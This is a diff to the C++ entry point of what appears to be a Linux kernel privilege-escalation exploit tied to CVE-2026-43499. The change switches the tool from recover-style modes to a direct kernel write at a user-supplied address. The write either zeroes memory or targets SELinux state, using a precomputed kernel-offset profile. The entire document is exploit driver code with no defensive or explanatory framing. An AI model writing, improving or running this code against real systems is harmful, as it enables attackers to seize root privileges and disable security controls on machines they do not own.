@@ -5,54 +5,45 @@
 #include "support/fatal_error.hpp"
 
 #include <array>
+#include <cstdlib>
 #include <string_view>
 
 using namespace lsprivilege;
 
 int main(int argc, char **argv) {
     try {
+        if (argc != 4) {
+            pr_error("usage: %s <nominal_hex_addr> <zero|selinux> <profile_path>\n",
+                     argv[0]);
+            return 1;
+        }
+
+        errno = 0;
+        char *end = nullptr;
+        const unsigned long long parsed = strtoull(argv[1], &end, 16);
+        if (errno != 0 || parsed == 0 || !end || *end != '\0') {
+            pr_error("invalid nominal address: %s\n", argv[1]);
+            return 1;
+        }
+
+        const std::string_view mode(argv[2]);
+        bool leaf = true;
+        if (mode == "zero") {
+            leaf = true;
+        } else if (mode == "selinux") {
+            leaf = false;
+        } else {
+            pr_error("unknown write mode: %s (expected zero or selinux)\n", argv[2]);
+            return 1;
+        }
+
+        const char *profile_path = argv[3];
         profile::kernel_offsets decoded = {};
         std::array<char, 256> release_buf{};
         binary_profile::component_ids ids{};
-        const char *prebuilt_path = nullptr;
-        config::RunMode run_mode = config::RunMode::Full;
-        uint64_t zero_addr = 0;
-
-        for (int32_t i = 1; i < argc; i++) {
-            if (std::string_view(argv[i]) == "--force-attack") {
-                /* kept for compatibility with existing callers */
-            } else if (std::string_view(argv[i]) == "--load-prebuilt-profile" && i + 1 < argc) {
-                prebuilt_path = argv[++i];
-            } else if (std::string_view(argv[i]) == "--w1-only") {
-                run_mode = config::RunMode::W1Only;
-            } else if (std::string_view(argv[i]) == "--zero-only" && i + 1 < argc) {
-                const char *arg = argv[++i];
-                errno = 0;
-                char *end = nullptr;
-                const unsigned long long parsed = strtoull(arg, &end, 16);
-                if (errno != 0 || parsed == 0 || !end || *end != '\0') {
-                    pr_error("invalid --zero-only image address: %s\n", arg);
-                    return 1;
-                }
-                run_mode = config::RunMode::ZeroOnly;
-                zero_addr = static_cast<uint64_t>(parsed);
-            } else {
-                pr_error("usage: %s --load-prebuilt-profile <bin> [--force-attack] "
-                         "(--w1-only | --zero-only <nominal_hex_addr>)\n", argv[0]);
-                return 1;
-            }
-        }
-        if (!prebuilt_path) {
-            pr_error("missing --load-prebuilt-profile\n");
-            return 1;
-        }
-        if (run_mode == config::RunMode::Full) {
-            pr_error("choose --w1-only or --zero-only\n");
-            return 1;
-        }
-        if (profile_entry::read_priv1_file(prebuilt_path, &decoded, release_buf.data(),
+        if (profile_entry::read_priv1_file(profile_path, &decoded, release_buf.data(),
                                            release_buf.size(), &ids) != 0) {
-            pr_error("cannot load profile\n");
+            pr_error("cannot load profile: %s\n", profile_path);
             return 1;
         }
         if (decoded.route_kind() != profile::RouteKind::MulticastWaiter) {
@@ -61,14 +52,13 @@ int main(int argc, char **argv) {
         }
 
         auto &runtime = config::runtime_config_snapshot();
-        runtime.run_mode = run_mode;
-        runtime.zero_write.enabled = run_mode == config::RunMode::ZeroOnly;
-        runtime.zero_write.image_addr = zero_addr;
-        runtime.zero_write.leaf = true;
+        runtime.write.enabled = true;
+        runtime.write.image_addr = static_cast<uint64_t>(parsed);
+        runtime.write.leaf = leaf;
 
         auto &session = session::g_exploit_session;
         const session::StageResult result =
-                session::backend::Cve2026_43499Policy::run_recover(session, decoded);
+                session::backend::Cve2026_43499Policy::run_write(session, decoded);
         return result == session::StageResult::Failed ? 1 : 0;
     } catch (const FatalError &) {
         return 1;
